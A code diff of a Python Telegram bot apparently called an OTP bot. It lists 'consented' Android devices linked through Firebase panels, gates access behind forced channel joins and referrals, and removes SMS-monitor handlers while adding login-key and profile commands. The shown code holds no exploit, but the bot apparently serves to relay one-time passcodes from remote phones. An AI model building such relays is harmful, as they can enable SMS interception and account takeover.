+        dev = shared_db.get_consented_device(key, viewer_user_id=uid, is_admin=is_adm)
+        if not dev:
+            await _safe_edit_callback_message(
+                q,
+                f"{tg_emoji('ERROR_CROSS')} Consented device not found.",
+                reply_markup=InlineKeyboardMarkup([[styled_button("BACK", "device_list", "danger", emoji_name="BACK_ARROW")]]),
+            )
+            return
+        await _safe_edit_callback_message(
+            q,
+            f"{tg_emoji('DEVICE_PHONE')} {dev['name']}\n\n"
+            f"UID: <code>{dev['device_uid']}</code>\n"
+            f"Panel: <code>{dev['panel_tag']}</code>\n"
+            f"Status: {'ONLINE' if dev['online'] else 'OFFLINE'} ({dev['status_source']})\n"
+            f"{tg_emoji('NETWORK_SIGNAL')} Network: {dev['network']}\n"
+            f"{tg_emoji('ANDROID_OS')} Android: {dev['android_version']}\n"
+            f"{tg_emoji('BATTERY_POWER')} Battery: {dev['battery']}\n"
+            f"{tg_emoji('TIMER_CLOCK')} Last seen: {dev['last_seen_at']}",
+            reply_markup=device_actions_kb(dev["device_key"]),
+        )
+        return
+
+    if data == "noop":
+        await q.answer("Current page")
+
+
+# ============================================================
+# BACKGROUND MAINTENANCE & SHUTDOWN
+# ============================================================
+async def _maintenance_loop(bot):
+    loop_count = 0
+    while True:
+        try:
+            await asyncio.sleep(ACCESS_CHECK_INTERVAL)
+            _sync_runtime_flags_from_db()
+            loop_count += 1
+            if loop_count % max(1, CLEANUP_INTERVAL // ACCESS_CHECK_INTERVAL) == 0:
+                gc.collect()
+            for uid, task in list(admin_panel_live_tasks.items()):
+                if task.done():
+                    admin_panel_live_tasks.pop(uid, None)
+            if REQUIRED_CHANNELS:
+                for uid in list(known_users):
+                    if _is_admin(uid):
+                        continue
+                    joined, _ = await _check_required_channels(bot, uid)
+                    previous = user_access_state.get(uid)
+                    user_access_state[uid] = joined
+                    if previous is True and not joined:
+                        verified_access_users.discard(uid)
+                        shared_db.upsert_user(uid, captcha_verified=False, force_join_verified=False)
+                        referrer_id = await check_referred_user_left(uid)
+                        if referrer_id:
+                            try:
+                                await _safe_send_html(
+                                    bot,
+                                    referrer_id,
+                                    _bold_blockquote(f"{tg_emoji('WARNING_SIGN')} ACCESS REVOKED\n\nA referred user left a required channel."),
+                                )
+                            except Exception:
+                                pass
+                        try:
+                            await _safe_send_html(
+                                bot,
+                                uid,
+                                _bold_blockquote(f"{tg_emoji('WARNING_SIGN')} ACCESS RESTRICTED\n\nRejoin required channels to continue."),
+                                reply_markup=_force_join_kb(),
+                            )
+                        except Exception:
+                            pass
+        except asyncio.CancelledError:
+            raise
+        except Exception as exc:
+            logger.error("maintenance loop error: %s", exc)
+
+
+async def _post_stop():
+    for task in list(admin_panel_live_tasks.values()):
+        if not task.done():
+            task.cancel()
+    if admin_panel_live_tasks:
+        await asyncio.gather(*admin_panel_live_tasks.values(), return_exceptions=True)
+    admin_panel_live_tasks.clear()
+
+
+async def _telegram_error_handler(update: object, context: ContextTypes.DEFAULT_TYPE):
+    error = context.error
+    logger.error(
+        "telegram handler error update=%s: %s",
+        type(update).__name__,
+        error,
+        exc_info=(type(error), error, error.__traceback__) if error else None,
+    )
+
+
+# ============================================================
+# APPLICATION BUILDER & ASYNC RUNNER HOOKS
 # ============================================================
 async def _bot_post_init(application):
     global bot_instance, BOT_USERNAME
     bot_instance = application.bot
     try:
         me = await application.bot.get_me()
-        BOT_USERNAME = me.username or "YourBot"
+        BOT_USERNAME = me.username or "KohliOTPBot"
         logger.info("Bot username cached: @%s", BOT_USERNAME)
     except Exception as exc:
         logger.warning("could not cache bot username: %s", exc)
-        BOT_USERNAME = "YourBot"
-    application.bot_data["maintenance_task"] = asyncio.create_task(
-        _maintenance_loop(application.bot))
-    application.bot_data["device_refresh_task"] = asyncio.create_task(
-        _global_device_refresh_loop())
+    application.bot_data["maintenance_task"] = asyncio.create_task(_maintenance_loop(application.bot))
+    application.bot_data["device_refresh_task"] = asyncio.create_task(_global_device_refresh_loop())
 
 
 async def _bot_post_stop(application, *, close_db: bool = True):
-    task = application.bot_data.pop("maintenance_task", None)
-    if task and not task.done():
-        task.cancel()
-        await asyncio.gather(task, return_exceptions=True)
-    task = application.bot_data.pop("device_refresh_task", None)
-    if task and not task.done():
-        task.cancel()
-        await asyncio.gather(task, return_exceptions=True)
-    await _post_stop(application)
+    for key in ("maintenance_task", "device_refresh_task"):
+        task = application.bot_data.pop(key, None)
+        if task and not task.done():
+            task.cancel()
+            await asyncio.gather(task, return_exceptions=True)
+    await _post_stop()
     if close_db:
         shared_db.close()
 
@@ -3336,30 +2307,40 @@ def build_application(token: Optional[str] = None, *, close_db_on_shutdown: bool
     global bot_instance
     resolved_token = (token if token is not None else BOT_TOKEN).strip()
     if not resolved_token:
-        raise RuntimeError(
-            "BOT_TOKEN is not set. Configure BOT_TOKEN in environment variables or config/.env."
-        )
+        raise RuntimeError("BOT_TOKEN is not set. Configure BOT_TOKEN in environment variables or config/.env.")
 
     app = Application.builder().token(resolved_token).build()
     bot_instance = app.bot
 
     app.add_handler(CommandHandler("start", start_cmd))
     app.add_handler(CommandHandler("panel", panel_cmd))
+    app.add_handler(CommandHandler("loginkey", login_key_cmd))
+    app.add_handler(CommandHandler("profile", profile_cmd))
+    app.add_handler(CommandHandler("status", status_cmd))
+    app.add_handler(CommandHandler("help", help_cmd))
     app.add_handler(CommandHandler("admin", admin_cmd))
-    app.add_handler(CallbackQueryHandler(
-        open_panel_unconfigured_callback,
-        pattern="^open_panel_unconfigured$"))
-    app.add_handler(CallbackQueryHandler(
-        admin_callback,
-        pattern=r"^admin_(back|stats|channels|add_channel|add_firebase|manage_fb|broadcast|toggle_maintenance|toggle_captcha|remove_channel:\d+|fb_refresh:\d+|fb_delete:\d+|fb_info:\d+|gift_access|gift_single|gift_all)$"))
-    app.add_handler(CallbackQueryHandler(generate_number_callback,
-                                          pattern="^generate_number$"))
-    app.add_handler(CallbackQueryHandler(
-        menu_callback,
-        pattern=r"^(device_list|menu_back|dev:.+|sms_refresh:.+|sms:.+|smsmon:.+|smsmon_stop:.+|force_verify|scan_active|scan_fb:\d+|delete_fb:\d+|fbnoop:\d+|noop|devpage:\d+|manage_firebase)$"))
-    app.add_handler(MessageHandler(
-        filters.TEXT & ~filters.COMMAND & filters.ChatType.PRIVATE,
-        text_router))
+    app.add_handler(
+        CallbackQueryHandler(
+            admin_callback,
+            pattern=(
+                r"^admin_(back|stats|channels|add_channel|add_firebase|manage_fb|broadcast|"
+                r"toggle_maintenance|toggle_captcha|remove_channel:.+|set_default_channel:.+|"
+                r"verify_channel:.+|fb_refresh:.+|fb_approve:.+|fb_delete:.+|fb_info:.+|"
+                r"gift_access|gift_single|gift_all)$"
+            ),
+        )
+    )
+    app.add_handler(
+        CallbackQueryHandler(
+            menu_callback,
+            pattern=(
+                r"^(device_list|menu_back|dev:.+|force_verify|scan_active|noop|devpage:\d+|"
+                r"get_login_key|user_profile|bot_status|help_support|private_channel_notice|"
+                r"open_panel_unconfigured)$"
+            ),
+        )
+    )
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND & filters.ChatType.PRIVATE, text_router))
     app.add_error_handler(_telegram_error_handler)
 
     app.post_init = _bot_post_init
@@ -3410,18 +2391,8 @@ async def stop_bot_async(app: Application, *, close_db: bool = False) -> None:
 
 
 def main():
-    print("=" * 60)
-    print("  Firebase Connector — OTP Bot FINAL")
-    print(f"  Max Firebases: {MAX_FIREBASES}")
-    print(f"  Global FBs: {len(global_fb_list)}")
-    print(f"  Force-join: {len(REQUIRED_CHANNELS)}")
-    print(f"  Captcha: {'ON' if captcha_enabled else 'OFF'}")
-    print(f"  Referral: 1 refer = {REFERRAL_HOURS} hours")
-    print(f"  SMS Monitor idle timeout: {SMS_MONITOR_IDLE_TIMEOUT // 60} minutes")
-    print("=" * 60)
-
     app = build_application()
-    print("Bot running...")
+    logger.info("Bot running standalone...")
     app.run_polling(allowed_updates=Update.ALL_TYPES, drop_pending_updates=True)
 
 
